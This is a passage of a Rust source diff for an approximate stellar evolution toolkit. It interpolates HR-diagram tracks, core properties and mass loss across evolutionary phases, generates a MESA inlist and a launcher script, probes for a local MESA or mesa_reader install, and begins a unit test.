+    let (remnant_mass_target, remnant_label) = expected_remnant_mass_msun(m0, z);
+    let min_core_mass = remnant_mass_target.min(m0 * 0.90);
+
+    // Phase boundary fractions along normalized step index u in [0, 1]
+    let u_tams = 0.42;
+    let u_sgb = 0.50;
+    let u_rgb = 0.64;
+    let u_he = 0.82;
+    let u_agb = if is_massive { 0.95 } else { 0.92 };
+
+    // Convex Hertzsprung-Gap / subgiant luminosity endpoint shared by SGB and RGB/RSG tracks
+    let sgb_end_log_l = lerp(tams_log_l, rgb_tip_log_l, if is_massive { 0.15 } else { 0.20 });
+
+    let mut track = Vec::with_capacity(n_steps);
+    let mut current_mass = m0;
+    let mut prev_age_yr = 0.0;
+
+    let mut idx_tams = 0usize;
+    let mut idx_rgb_tip = 0usize;
+    let mut idx_he_burn = 0usize;
+    let mut idx_agb_tip = 0usize;
+
+    for i in 0..n_steps {
+        let u = if n_steps > 1 {
+            i as f64 / (n_steps - 1) as f64
+        } else {
+            0.0
+        };
+
+        // Determine phase, physical age, HR coordinates, core (Tc, rhoc), composition, and Kippenhahn zones
+        let (
+            phase,
+            age_yr,
+            log_l,
+            log_r,
+            log_tc,
+            log_rhoc,
+            center_h1,
+            center_he4,
+            center_c12,
+            he_core_frac,
+            co_core_frac,
+            conv_core_frac,
+            conv_env_bot_frac,
+            h_burn_bot_frac,
+            h_burn_top_frac,
+            he_burn_bot_frac,
+            he_burn_top_frac,
+            log_eps_nuc_max,
+        ) = if u <= u_tams {
+            let p = (u / u_tams).clamp(0.0, 1.0);
+            let s = smoothstep(p);
+            let phase = if i == 0 {
+                MesaPhase::Zams
+            } else {
+                MesaPhase::MainSequence
+            };
+            let age = tau_ms * p;
+            let log_l = lerp(zams_log_l, tams_log_l, p.powf(1.35));
+            let log_r = lerp(zams_log_r, tams_log_r, p.powf(1.65));
+            let log_tc = lerp(zams_log_tc, zams_log_tc + 0.16, p.powf(1.5));
+            let log_rhoc = lerp(zams_log_rhoc, zams_log_rhoc + 0.55, p.powf(1.8));
+
+            let x_c = (initial_x * (1.0 - p.powf(1.15))).clamp(0.0, initial_x);
+            let y_c = (1.0 - z - x_c).clamp(0.0, 1.0 - z);
+            let c_c = 0.0;
+
+            let he_core = 0.08 * p.powf(2.2) * (1.0 + 1.5 * zams_conv_frac);
+            // Convective core recedes slightly during MS for massive stars
+            let c_core = if zams_conv_frac > 0.0 {
+                (zams_conv_frac * (1.0 - 0.30 * p)).max(0.0)
+            } else {
+                0.0
+            };
+            // Surface convective envelope for low-mass stars (deep at 0.5 Msun, ~0.71 at 1 Msun, absent > 1.5 Msun)
+            let c_env_bot = if m0 <= 1.45 {
+                let f = ((m0 - 0.5) / 0.95).clamp(0.0, 1.0);
+                lerp(0.32, 0.99, f.powf(0.75)) + 0.03 * s
+            } else {
+                1.0
+            };
+            let h_top = if c_core > 0.0 {
+                (c_core + 0.05).min(0.85)
+            } else {
+                (0.18 * (1.0 - 0.25 * p)).max(0.08)
+            };
+            let eps = (1.2 + 2.8 * m0.log10() + 0.4 * p).clamp(0.5, 6.5);
+            (
+                phase,
+                age,
+                log_l,
+                log_r,
+                log_tc,
+                log_rhoc,
+                x_c,
+                y_c,
+                c_c,
+                he_core,
+                0.0,
+                c_core,
+                c_env_bot.clamp(0.25, 1.0),
+                0.0,
+                h_top,
+                0.0,
+                0.0,
+                eps,
+            )
+        } else if u <= u_sgb {
+            if idx_tams == 0 {
+                idx_tams = i.saturating_sub(1);
+            }
+            let p = ((u - u_tams) / (u_sgb - u_tams)).clamp(0.0, 1.0);
+            let s = smoothstep(p);
+            let age = tau_ms + tau_sgb * p;
+            let sgb_log_l = lerp(tams_log_l, sgb_end_log_l, s);
+            let sgb_log_teff = lerp(
+                stefan_boltzmann_log_teff(tams_log_l, tams_log_r),
+                hayashi_log_teff + 0.04,
+                s,
+            );
+            let log_r = 0.5 * (sgb_log_l - 4.0 * (sgb_log_teff - LOG_T_EFF_SUN));
+            let log_tc = lerp(zams_log_tc + 0.16, zams_log_tc + 0.42, s);
+            let log_rhoc = lerp(
+                zams_log_rhoc + 0.55,
+                if is_massive {
+                    zams_log_rhoc + 1.5
+                } else {
+                    4.1
+                },
+                s,
+            );
+            let he_core = lerp(
+                (0.11 + 0.20 * zams_conv_frac).min(0.45),
+                (0.16 + 0.24 * zams_conv_frac).min(0.50),
+                s,
+            );
+            let c_env_bot = lerp(if m0 <= 1.45 { 0.74 } else { 0.99 }, 0.45, s);
+            let eps = (3.0 + 2.2 * m0.log10()).clamp(2.5, 7.2);
+            (
+                MesaPhase::Subgiant,
+                age,
+                sgb_log_l,
+                log_r,
+                log_tc,
+                log_rhoc,
+                0.0,
+                (1.0 - z).clamp(0.0, 1.0),
+                0.0,
+                he_core,
+                0.0,
+                0.0,
+                c_env_bot.clamp(0.25, 1.0),
+                he_core,
+                (he_core + 0.06).min(0.95),
+                0.0,
+                0.0,
+                eps,
+            )
+        } else if u <= u_rgb {
+            let p = ((u - u_sgb) / (u_rgb - u_sgb)).clamp(0.0, 1.0);
+            let s = smoothstep(p);
+            let age = tau_ms + tau_sgb + tau_rgb * p;
+            let log_l = lerp(sgb_end_log_l, rgb_tip_log_l, p.powf(0.85));
+            let log_teff = lerp(hayashi_log_teff + 0.04, rgb_tip_log_teff, s);
+            let log_r = 0.5 * (log_l - 4.0 * (log_teff - LOG_T_EFF_SUN));
+            let tc_end = if is_massive { 8.22 } else { 8.02 };
+            let rhoc_end = if is_massive {
+                (3.4 - 0.4 * (m0 / 15.0).log10()).clamp(2.7, 3.6)
+            } else if is_intermediate {
+                4.4
+            } else {
+                5.75
+            };
+            let log_tc = lerp(zams_log_tc + 0.42, tc_end, s);
+            let log_rhoc = lerp(if is_massive { zams_log_rhoc + 1.5 } else { 4.1 }, rhoc_end, s);
+
+            let he_core_start = (0.16 + 0.24 * zams_conv_frac).min(0.50);
+            let he_core_end = if is_massive {
+                (0.28 + 0.22 * zams_conv_frac).min(0.58)
+            } else {
+                (0.45 / m0).clamp(0.18, 0.52)
+            };
+            let he_core = lerp(he_core_start, he_core_end, s);
+            // First dredge-up: deep convective envelope reaches close to H-burning shell
+            let c_env_bot = lerp(0.45, (he_core + 0.07).min(0.85), s);
+            let phase = if is_massive {
+                MesaPhase::Supergiant
+            } else {
+                MesaPhase::Rgb
+            };
+            let eps = (4.2 + 1.8 * m0.log10() + 1.2 * s).clamp(4.0, 8.2);
+            (
+                phase,
+                age,
+                log_l,
+                log_r,
+                log_tc,
+                log_rhoc,
+                0.0,
+                (1.0 - z).clamp(0.0, 1.0),
+                0.0,
+                he_core,
+                0.0,
+                0.0,
+                c_env_bot.clamp(he_core + 0.04, 0.98),
+                he_core,
+                (he_core + 0.045).min(0.95),
+                0.0,
+                0.0,
+                eps,
+            )
+        } else if u <= u_he {
+            if idx_rgb_tip == 0 {
+                idx_rgb_tip = i.saturating_sub(1);
+            }
+            let p = ((u - u_rgb) / (u_he - u_rgb)).clamp(0.0, 1.0);
+            let s = smoothstep(p);
+            let age = tau_ms + tau_sgb + tau_rgb + tau_he * p;
+            // Smooth excursion to HB / Blue Loop / WR
+            let loop_env = (std::f64::consts::PI * p).sin().powf(0.75);
+            let log_l = if is_massive {
+                lerp(rgb_tip_log_l, he_burn_log_l, s)
+            } else if is_intermediate {
+                lerp(rgb_tip_log_l, he_burn_log_l, (p * 3.0).min(1.0)) + 0.08 * loop_env
+            } else {
+                lerp(rgb_tip_log_l, he_burn_log_l, (p * 4.5).min(1.0))
+            };
+            let log_teff = if is_massive && is_wr_candidate {
+                lerp(rgb_tip_log_teff, he_burn_log_teff, s)
+            } else if is_intermediate {
+                lerp(rgb_tip_log_teff, he_burn_log_teff, loop_env)
+            } else {
+                lerp(rgb_tip_log_teff, he_burn_log_teff, (p * 4.0).min(1.0))
+            };
+            let log_r = 0.5 * (log_l - 4.0 * (log_teff - LOG_T_EFF_SUN));
+            let log_tc = lerp(8.08, if is_massive { 8.55 } else { 8.32 }, s);
+            let log_rhoc = lerp(
+                if is_massive { 3.1 } else { 4.25 },
+                if is_massive { 3.7 } else { 4.75 },
+                s,
+            );
+
+            let y_c = ((1.0 - z) * (1.0 - p.powf(1.1))).clamp(0.0, 1.0 - z);
+            let c_c = ((1.0 - z - y_c) * 0.55).clamp(0.0, 1.0 - z);
+            let he_core = if is_massive {
+                (0.32 + 0.22 * zams_conv_frac).min(0.62)
+            } else {
+                (0.48 / m0).clamp(0.20, 0.55)
+            };
+            let co_core = he_core * 0.58 * p.powf(1.2);
+            // Convective He-burning core
+            let c_core = (he_core * 0.45 * (1.0 - 0.20 * p)).max(0.04);
+            let c_env_bot = if is_massive && is_wr_candidate {
+                0.98
+            } else if is_intermediate {
+                lerp(0.42, 0.82, loop_env)
+            } else {
+                0.68
+            };
+            let phase = if is_massive && is_wr_candidate && p > 0.45 {
+                MesaPhase::WolfRayet
+            } else {
+                MesaPhase::CoreHeBurn
+            };
+            let eps = (5.0 + 1.5 * m0.log10() + 0.8 * p).clamp(4.5, 8.8);
+            (
+                phase,
+                age,
+                log_l,
+                log_r,
+                log_tc,
+                log_rhoc,
+                0.0,
+                y_c,
+                c_c,
+                he_core,
+                co_core,
+                c_core,
+                c_env_bot.clamp(he_core + 0.04, 1.0),
+                he_core,
+                (he_core + 0.035).min(0.96),
+                0.0,
+                c_core,
+                eps,
+            )
+        } else if u <= u_agb {
+            if idx_he_burn == 0 {
+                idx_he_burn = i.saturating_sub(1);
+            }
+            let p = ((u - u_he) / (u_agb - u_he)).clamp(0.0, 1.0);
+            let s = smoothstep(p);
+            let age = tau_ms + tau_sgb + tau_rgb + tau_he + tau_late * 0.85 * p;
+            let log_l = lerp(he_burn_log_l, agb_tip_log_l, s);
+            let log_teff = lerp(he_burn_log_teff, agb_tip_log_teff, s);
+            let log_r = 0.5 * (log_l - 4.0 * (log_teff - LOG_T_EFF_SUN));
+            let log_tc = lerp(
+                if is_massive { 8.55 } else { 8.32 },
+                if is_massive { 9.25 } else { 8.55 },
+                s,
+            );
+            let log_rhoc = lerp(
+                if is_massive { 3.7 } else { 4.75 },
+                if is_massive { 7.6 } else { 6.2 },
+                s,
+            );
+
+            let he_core = if is_massive {
+                (0.35 + 0.22 * zams_conv_frac).min(0.64)
+            } else {
+                (remnant_mass_target / m0).clamp(0.22, 0.72)
+            };
+            let co_core = (he_core * lerp(0.62, 0.90, s)).min(he_core - 0.02);
+            let c_core = if is_massive { co_core * 0.45 } else { 0.0 };
+            let c_env_bot = if is_massive && is_wr_candidate {
+                0.99
+            } else {
+                (he_core + 0.05).min(0.95)
+            };
+            let phase = if is_massive {
+                if is_wr_candidate {
+                    MesaPhase::WolfRayet
+                } else {
+                    MesaPhase::Supergiant
+                }
+            } else {
+                MesaPhase::Agb
+            };
+            let eps = (6.0 + 2.0 * m0.log10() + 1.5 * s).clamp(5.5, 10.5);
+            (
+                phase,
+                age,
+                log_l,
+                log_r,
+                log_tc,
+                log_rhoc,
+                0.0,
+                0.0,
+                if is_massive { 0.15 * (1.0 - s) } else { 0.42 },
+                he_core,
+                co_core,
+                c_core,
+                c_env_bot,
+                he_core,
+                (he_core + 0.025).min(0.98),
+                co_core,
+                (co_core + 0.025).min(he_core),
+                eps,
+            )
+        } else {
+            if idx_agb_tip == 0 {
+                idx_agb_tip = i.saturating_sub(1);
+            }
+            let p = ((u - u_agb) / (1.0 - u_agb)).clamp(0.0, 1.0);
+            let s = smoothstep(p);
+            let age = tau_ms + tau_sgb + tau_rgb + tau_he + tau_late * (0.85 + 0.15 * p);
+            if is_massive {
+                // Pre-SN core contraction to Fe core collapse
+                let log_l = agb_tip_log_l + 0.02 * s;
+                let log_teff = agb_tip_log_teff;
+                let log_r = 0.5 * (log_l - 4.0 * (log_teff - LOG_T_EFF_SUN));
+                let log_tc = lerp(9.25, 9.85, s);
+                let log_rhoc = lerp(7.6, 9.6, s);
+                let he_core = (0.36 + 0.22 * zams_conv_frac).min(0.65);
+                let co_core = (he_core * 0.92).min(he_core - 0.02);
+                (
+                    MesaPhase::CoreCollapse,
+                    age,
+                    log_l,
+                    log_r,
+                    log_tc,
+                    log_rhoc,
+                    0.0,
+                    0.0,
+                    0.0,
+                    he_core,
+                    co_core,
+                    co_core * 0.35,
+                    0.99,
+                    he_core,
+                    (he_core + 0.02).min(0.99),
+                    co_core,
+                    (co_core + 0.02).min(he_core),
+                    11.2,
+                )
+            } else {
+                // Post-AGB blueward excursion -> White Dwarf cooling track
+                let log_l = lerp(agb_tip_log_l, -1.2, p.powf(1.6));
+                let log_teff = if p < 0.45 {
+                    lerp(agb_tip_log_teff, 5.05, p / 0.45)
+                } else {
+                    lerp(5.05, 4.35, (p - 0.45) / 0.55)
+                };
+                let log_r = 0.5 * (log_l - 4.0 * (log_teff - LOG_T_EFF_SUN));
+                let log_tc = lerp(8.55, 7.65, s);
+                let log_rhoc = lerp(6.2, 6.45, s);
+                let wd_frac = (remnant_mass_target / m0).clamp(0.15, 0.95);
+                (
+                    MesaPhase::WhiteDwarf,
+                    age,
+                    log_l,
+                    log_r,
+                    log_tc,
+                    log_rhoc,
+                    0.0,
+                    0.0,
+                    0.45,
+                    wd_frac,
+                    wd_frac * 0.96,
+                    0.0,
+                    1.0,
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0,
+                )
+            }
+        };
+
+        let log_teff = stefan_boltzmann_log_teff(log_l, log_r);
+        let dt_yr = (age_yr - prev_age_yr).max(0.0);
+        prev_age_yr = age_yr;
+
+        let mdot = compute_wind_mdot_msun_yr(
+            wind_scheme,
+            wind_eta,
+            &WindEvalState {
+                mass_msun: current_mass,
+                log_l_lsun: log_l,
+                log_r_rsun: log_r,
+                log_teff_k: log_teff,
+                metallicity_z: z,
+                phase,
+            },
+        );
+
+        if i > 0 && wind_scheme != MesaWindScheme::None && wind_eta > 0.0 {
+            let dm = (mdot * dt_yr).max(0.0);
+            // Smoothly approach remnant mass during AGB superwind / post-AGB envelope ejection
+            let env_eject = if !is_massive && phase == MesaPhase::WhiteDwarf {
+                (current_mass - min_core_mass).max(0.0) * 0.45
+            } else {
+                0.0
+            };
+            current_mass = (current_mass - dm - env_eject).max(min_core_mass);
+        }
+
+        let log_g = surface_gravity_log_g(current_mass, log_r);
+        let log_mdot = if mdot > 1e-20 { mdot.log10() } else { -20.0 };
+
+        // Convert fractional mass coordinates into physical [M_sun], bounded strictly by current_mass
+        let he_core_m = (he_core_frac * m0).clamp(0.0, current_mass);
+        let co_core_m = (co_core_frac * m0).clamp(0.0, he_core_m);
+        let conv_core_m = (conv_core_frac * m0).clamp(0.0, current_mass);
+        let overshoot_m = if conv_core_m > 0.0 {
+            (conv_core_m + f_ov * 1.8 * m0.min(current_mass) * 0.35).clamp(conv_core_m, current_mass)
+        } else {
+            0.0
+        };
+        let conv_env_bot_m = (conv_env_bot_frac * current_mass).clamp(conv_core_m, current_mass);
+        let h_bot_m = (h_burn_bot_frac * m0).clamp(0.0, current_mass);
+        let h_top_m = (h_burn_top_frac * m0).clamp(h_bot_m, current_mass);
+        let he_bot_m = (he_burn_bot_frac * m0).clamp(0.0, current_mass);
+        let he_top_m = (he_burn_top_frac * m0).clamp(he_bot_m, current_mass);
+
+        track.push(MesaTrackPoint {
+            model_number: i + 1,
+            age_yr,
+            log_age_yr: age_yr.max(1.0).log10(),
+            phase,
+            mass_msun: current_mass,
+            he_core_mass_msun: he_core_m,
+            co_core_mass_msun: co_core_m,
+            log_l_lsun: log_l,
+            log_teff_k: log_teff,
+            log_r_rsun: log_r,
+            log_g_cgs: log_g,
+            log_tc_k: log_tc,
+            log_rhoc_cgs: log_rhoc,
+            center_h1,
+            center_he4,
+            center_c12,
+            log_mdot_msun_yr: log_mdot,
+            conv_core_top_msun: conv_core_m,
+            overshoot_top_msun: overshoot_m,
+            conv_env_bot_msun: conv_env_bot_m,
+            h_burn_bot_msun: h_bot_m,
+            h_burn_top_msun: h_top_m,
+            he_burn_bot_msun: he_bot_m,
+            he_burn_top_msun: he_top_m,
+            log_eps_nuc_max,
+        });
+    }
+
+    let last_idx = track.len().saturating_sub(1);
+    let make_marker = |id: &str, label: &str, idx: usize| -> MesaPhaseMarker {
+        let pt = &track[idx.min(last_idx)];
+        MesaPhaseMarker {
+            id: id.to_string(),
+            label: label.to_string(),
+            step_index: idx.min(last_idx),
+            age_yr: pt.age_yr,
+            mass_msun: pt.mass_msun,
+            log_l_lsun: pt.log_l_lsun,
+            log_teff_k: pt.log_teff_k,
+            log_tc_k: pt.log_tc_k,
+            log_rhoc_cgs: pt.log_rhoc_cgs,
+        }
+    };
+
+    let markers = vec![
+        make_marker("zams", "ZAMS", 0),
+        make_marker("tams", "TAMS", idx_tams),
+        make_marker("rgb_tip", if is_massive { "RSG Ignition" } else { "RGB Tip" }, idx_rgb_tip),
+        make_marker("he_exhaust", "He Exhaustion", idx_he_burn),
+        make_marker(
+            "end",
+            if is_massive { "Core Collapse" } else { "WD Cooling" },
+            last_idx,
+        ),
+    ];
+
+    let peak_log_l = track
+        .iter()
+        .map(|p| p.log_l_lsun)
+        .fold(f64::NEG_INFINITY, f64::max);
+    let max_log_r = track
+        .iter()
+        .map(|p| p.log_r_rsun)
+        .fold(f64::NEG_INFINITY, f64::max);
+    let max_conv_core_frac = track
+        .iter()
+        .map(|p| p.conv_core_top_msun / m0)
+        .fold(0.0_f64, f64::max);
+    let max_log_tc_k = track
+        .iter()
+        .map(|p| p.log_tc_k)
+        .fold(f64::NEG_INFINITY, f64::max);
+    let max_log_rhoc_cgs = track
+        .iter()
+        .map(|p| p.log_rhoc_cgs)
+        .fold(f64::NEG_INFINITY, f64::max);
+
+    let final_pt = &track[last_idx];
+    let total_lifetime_myr = final_pt.age_yr / 1.0e6;
+    let ms_lifetime_myr = tau_ms / 1.0e6;
+    let zams_teff_k = 10.0_f64.powf(zams_log_teff);
+
+    let resolved = MesaResolvedConfig {
+        preset: req
+            .preset
+            .as_deref()
+            .map(|p| sanitize_mesa_identifier(p, "custom")),
+        initial_mass_msun: m0,
+        metallicity_z: z,
+        feh_dex,
+        initial_y,
+        initial_x,
+        overshoot_f_ov: f_ov,
+        wind_scheme,
+        wind_eta,
+        mixing_length_alpha: alpha_mlt,
+        n_steps,
+        project_name: project_name.clone(),
+    };
+
+    let summary = MesaSummary {
+        zams_log_l,
+        zams_log_teff,
+        zams_radius_rsun: 10.0_f64.powf(zams_log_r),
+        ms_lifetime_myr,
+        total_lifetime_myr,
+        peak_log_l,
+        max_radius_rsun: 10.0_f64.powf(max_log_r),
+        final_mass_msun: final_pt.mass_msun,
+        total_mass_lost_msun: (m0 - final_pt.mass_msun).max(0.0),
+        max_conv_core_frac,
+        max_log_tc_k,
+        max_log_rhoc_cgs,
+        remnant_type: remnant_label.to_string(),
+        spectral_type_zams: spectral_type_from_teff(zams_teff_k).to_string(),
+        feh_dex,
+    };
+
+    let inlist_project = generate_mesa_inlist(&resolved);
+    let run_mesa_sh = generate_mesa_run_script(&resolved);
+
+    MesaToolkitResult {
+        toolkit_id: "mesa".to_string(),
+        engine_mode: "native_rust".to_string(),
+        config: resolved,
+        summary,
+        track,
+        markers,
+        inlist_project,
+        run_mesa_sh,
+        bibtex: MESA_BIBTEX.to_string(),
+    }
+}
+
+// ---------------------------------------------------------------------------
+// Reproducible Exporters (`inlist_project` & `run_mesa.sh`)
+// ---------------------------------------------------------------------------
+
+/// Generate a canonical MESA r24.08.1 `inlist_project` Fortran namelist.
+pub fn generate_mesa_inlist(cfg: &MesaResolvedConfig) -> String {
+    let safe_name = sanitize_mesa_identifier(&cfg.project_name, "halosight_mesa_run");
+    let f0 = (cfg.overshoot_f_ov * 0.25).clamp(0.001, 0.01);
+    let cool_rgb = cfg.wind_scheme.mesa_cool_rgb_name();
+    let cool_agb = cfg.wind_scheme.mesa_cool_agb_name();
+    let hot_wind = cfg.wind_scheme.mesa_hot_name();
+    let reimers_eta = if cfg.wind_scheme == MesaWindScheme::Reimers
+        || cfg.wind_scheme == MesaWindScheme::Blocker
+    {
+        cfg.wind_eta
+    } else {
+        0.0
+    };
+    let blocker_eta = if cfg.wind_scheme == MesaWindScheme::Blocker {
+        cfg.wind_eta
+    } else {
+        0.0
+    };
+    let dutch_eta = if cfg.wind_scheme == MesaWindScheme::Dutch {
+        cfg.wind_eta
+    } else {
+        0.0
+    };
+
+    format!(
+        r#"! MESA 1D Stellar Evolution inlist_project
+! Generated by HaloSight MESA Studio (Paxton et al. 2011, 2019)
+! Project: {safe_name}
+
+&star_job
+  create_pre_main_sequence_model = .true.
+  save_model_when_terminate = .true.
+  save_model_filename = '{safe_name}_final.mod'
+  pgstar_flag = .false.
+/ ! end of star_job namelist
+
+&eos
+  ! Default MESA r24.08+ EOS (FreeEOS / OPAL / HELM / Skye)
+/ ! end of eos namelist
+
+&kap
+  Zbase = {z:.6}
+  kap_file_prefix = 'a09'
+  kap_lowT_prefix = 'lowT_fa05_a09p'
+/ ! end of kap namelist
+
+&controls
+  ! Initial stellar parameters
+  initial_mass = {mass:.4}
+  initial_z = {z:.6}
+  initial_y = {y:.6}
+
+  ! Mixing length theory & convective boundaries
+  mixing_length_alpha = {alpha:.3}
+  use_Ledoux_criterion = .true.
+  overshoot_scheme(1) = 'exponential'
+  overshoot_zone_type(1) = 'any'
+  overshoot_zone_loc(1) = 'core'
+  overshoot_bdy_loc(1) = 'top'
+  overshoot_f(1) = {fov:.4}
+  overshoot_f0(1) = {f0:.4}
+
+  ! Mass-loss wind prescription ({wind_label})
+  cool_wind_RGB_scheme = '{cool_rgb}'
+  cool_wind_AGB_scheme = '{cool_agb}'
+  hot_wind_scheme = '{hot_wind}'
+  Reimers_scaling_factor = {reimers_eta:.3}
+  Blocker_scaling_factor = {blocker_eta:.3}
+  Dutch_scaling_factor = {dutch_eta:.3}
+
+  ! Output cadence for history.data & Kippenhahn profiles
+  history_interval = 1
+  profile_interval = 25
+  max_num_profile_models = 80
+  log_directory = 'LOGS_{safe_name}'
+/ ! end of controls namelist
+"#,
+        safe_name = safe_name,
+        z = cfg.metallicity_z,
+        mass = cfg.initial_mass_msun,
+        y = cfg.initial_y,
+        alpha = cfg.mixing_length_alpha,
+        fov = cfg.overshoot_f_ov,
+        f0 = f0,
+        wind_label = cfg.wind_scheme.label(),
+        cool_rgb = cool_rgb,
+        cool_agb = cool_agb,
+        hot_wind = hot_wind,
+        reimers_eta = reimers_eta,
+        blocker_eta = blocker_eta,
+        dutch_eta = dutch_eta,
+    )
+}
+
+/// Generate a reproducible `run_mesa.sh` launcher + `py_mesa_reader` analysis snippet.
+pub fn generate_mesa_run_script(cfg: &MesaResolvedConfig) -> String {
+    let safe_name = sanitize_mesa_identifier(&cfg.project_name, "halosight_mesa_run");
+    format!(
+        r#"#!/usr/bin/env bash
+# Reproducible MESA 1D Stellar Evolution launcher
+# Generated by HaloSight MESA Studio (Paxton et al. 2011, 2019)
+set -euo pipefail
+
+PROJECT_NAME="{safe_name}"
+
+if [[ -z "${{MESA_DIR:-}}" ]]; then
+  echo "Error: MESA_DIR is not set. Install MESA SDK + MESA first:" >&2
+  echo "  https://docs.mesastar.org/en/latest/installation.html" >&2
+  exit 1
+fi
+
+if [[ ! -d "$PROJECT_NAME" ]]; then
+  cp -r "$MESA_DIR/star/work" "$PROJECT_NAME"
+fi
+
+cp inlist_project "$PROJECT_NAME/inlist_project"
+cd "$PROJECT_NAME"
+
+export OMP_NUM_THREADS="${{OMP_NUM_THREADS:-4}}"
+./clean
+./mk
+./rn
+
+# Optional: inspect history.data with py_mesa_reader
+if python3 -c "import mesa_reader" >/dev/null 2>&1; then
+  python3 - <<'PY'
+import mesa_reader as mr
+h = mr.MesaData("LOGS_{safe_name}/history.data")
+print(f"Models: {{len(h.model_number)}}, Final Age: {{h.star_age[-1]/1e6:.2f}} Myr, Final Mass: {{h.star_mass[-1]:.3f}} Msun")
+PY
+fi
+"#,
+        safe_name = safe_name
+    )
+}
+
+// ---------------------------------------------------------------------------
+// Safe Cached Local Bridge Probe (<= 3s timeout, kill+reap, ZERO raw paths)
+// ---------------------------------------------------------------------------
+
+#[derive(Debug, Deserialize)]
+struct PyMesaProbeOut {
+    mesa_reader: Option<String>,
+}
+
+/// Run a child command with a strict wall-clock timeout; kills and reaps the child on timeout.
+fn run_command_with_timeout(program: &str, args: &[&str], timeout: Duration) -> Option<Vec<u8>> {
+    let mut child = Command::new(program)
+        .args(args)
+        .stdin(Stdio::null())
+        .stdout(Stdio::piped())
+        .stderr(Stdio::null())
+        .spawn()
+        .ok()?;
+
+    let start = Instant::now();
+    loop {
+        match child.try_wait() {
+            Ok(Some(status)) => {
+                if !status.success() {
+                    return None;
+                }
+                let output = child.wait_with_output().ok()?;
+                return Some(output.stdout);
+            }
+            Ok(None) => {
+                if start.elapsed() >= timeout {
+                    let _ = child.kill();
+                    let _ = child.wait();
+                    return None;
+                }
+                std::thread::sleep(Duration::from_millis(25));
+            }
+            Err(_) => {
+                let _ = child.kill();
+                let _ = child.wait();
+                return None;
+            }
+        }
+    }
+}
+
+fn probe_mesa_bridge_uncached() -> MesaBridgeStatus {
+    // 1. Check MESA_DIR existence and optional version_number without exposing the path.
+    let (mesa_dir_configured, mesa_version) = match std::env::var("MESA_DIR") {
+        Ok(dir) if !dir.trim().is_empty() => {
+            let p = Path::new(dir.trim());
+            if p.is_dir() {
+                let ver_path = p.join("data").join("version_number");
+                let ver = std::fs::read_to_string(ver_path)
+                    .ok()
+                    .and_then(|s| sanitize_version_string(&s));
+                (true, ver)
+            } else {
+                (false, None)
+            }
+        }
+        _ => (false, None),
+    };
+
+    // 2. Check python3 + py_mesa_reader (`mesa_reader`) with <= 3s timeout; never emit sys.executable.
+    const PROBE_PY: &str = r#"import importlib.metadata as md, importlib.util as iu, json
+ver = None
+if iu.find_spec("mesa_reader") is not None:
+    try:
+        ver = md.version("mesa_reader")
+    except Exception:
+        ver = "installed"
+print(json.dumps({"mesa_reader": ver}))"#;
+
+    let py_out = run_command_with_timeout("python3", &["-I", "-c", PROBE_PY], PROBE_TIMEOUT);
+    let (python_available, py_mesa_reader_version) = match py_out {
+        Some(bytes) => {
+            let parsed = serde_json::from_slice::<PyMesaProbeOut>(&bytes).ok();
+            let ver = parsed
+                .and_then(|o| o.mesa_reader)
+                .and_then(|v| sanitize_version_string(&v));
+            (true, ver)
+        }
+        None => (false, None),
+    };
+
+    let py_mesa_reader_available = py_mesa_reader_version.is_some();
+    let external_bridge_ready = mesa_dir_configured || py_mesa_reader_available;
+    let active_mode = if mesa_dir_configured {
+        "Dual-Engine (Native Rust + Local MESA)".to_string()
+    } else if py_mesa_reader_available {
+        "Dual-Engine (Native Rust + py_mesa_reader)".to_string()
+    } else {
+        "Native Rust Engine".to_string()
+    };
+
+    MesaBridgeStatus {
+        toolkit_id: "mesa".to_string(),
+        native_engine: "cgs-core::mesa_toolkit (Rust)".to_string(),
+        native_available: true,
+        mesa_dir_configured,
+        mesa_version,
+        python_available,
+        py_mesa_reader_available,
+        py_mesa_reader_version,
+        external_bridge_ready,
+        active_mode,
+        install_hint: "pip install mesa-reader && export MESA_DIR=/path/to/mesa".to_string(),
+    }
+}
+
+/// Detect local MESA / `py_mesa_reader` availability with a 60-second in-process cache
+/// and a bounded 3-second subprocess timeout.
+pub fn detect_mesa_bridge() -> MesaBridgeStatus {
+    let lock = MESA_BRIDGE_CACHE.get_or_init(|| Mutex::new(None));
+    let mut guard = match lock.lock() {
+        Ok(g) => g,
+        Err(poisoned) => poisoned.into_inner(),
+    };
+    if let Some((ts, ref cached)) = *guard {
+        if ts.elapsed() < BRIDGE_CACHE_TTL {
+            return cached.clone();
+        }
+    }
+    let fresh = probe_mesa_bridge_uncached();
+    *guard = Some((Instant::now(), fresh.clone()));
+    fresh
+}
+
+// ---------------------------------------------------------------------------
+// Unit Tests
+// ---------------------------------------------------------------------------
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn solar_track_satisfies_stefan_boltzmann_and_monotonic_age() {
+        let req = mesa_preset_request("solar_1msun").expect("solar preset must exist");
+        let res = run_mesa_toolkit(&req);
+        assert_eq!(res.toolkit_id, "mesa");
+        assert_eq!(res.track.len(), 140);
+        assert!(res.summary.ms_lifetime_myr > 7000.0 && res.summary.ms_lifetime_myr < 13000.0);
+        assert!(res.summary.final_mass_msun >= 0.50 && res.summary.final_mass_msun <= 1.0);
+        assert_eq!(res.summary.spectral_type_zams, "G");
+
+        let mut prev_age = -1.0;
+        let mut prev_mass = res.config.initial_mass_msun + 1e-9;
+        for pt in &res.track {
+            assert!(pt.age_yr >= prev_age, "age must be monotonically non-decreasing");
+            assert!(pt.mass_msun <= prev_mass + 1e-12, "mass must be monotonically non-increasing");
+            prev_age = pt.age_yr;
+            prev_mass = pt.mass_msun;
+
+            // Exact Stefan-Boltzmann invariant: log L = 2 log R + 4 (log Teff - log T_sun)
+            let recon_log_l = 2.0 * pt.log_r_rsun + 4.0 * (pt.log_teff_k - LOG_T_EFF_SUN);
+            assert!(
+                (pt.log_l_lsun - recon_log_l).abs() < 1e-9,
+                "Stefan-Boltzmann mismatch: {} vs {}",
+                pt.log_l_lsun,
+                recon_log_l
+            );
+
+            // Kippenhahn mass coordinate bounds
+            assert!(pt.conv_core_top_msun >= 0.0 && pt.conv_core_top_msun <= pt.mass_msun + 1e-9);
+            assert!(pt.overshoot_top_msun >= pt.conv_core_top_msun - 1e-9);
+            assert!(pt.overshoot_top_msun <= pt.mass_msun + 1e-9);
+            assert!(pt.conv_env_bot_msun <= pt.mass_msun + 1e-9);
+            assert!(pt.he_core_mass_msun <= pt.mass_msun + 1e-9);
+            assert!(pt.co_core_mass_msun <= pt.he_core_mass_msun + 1e-9);
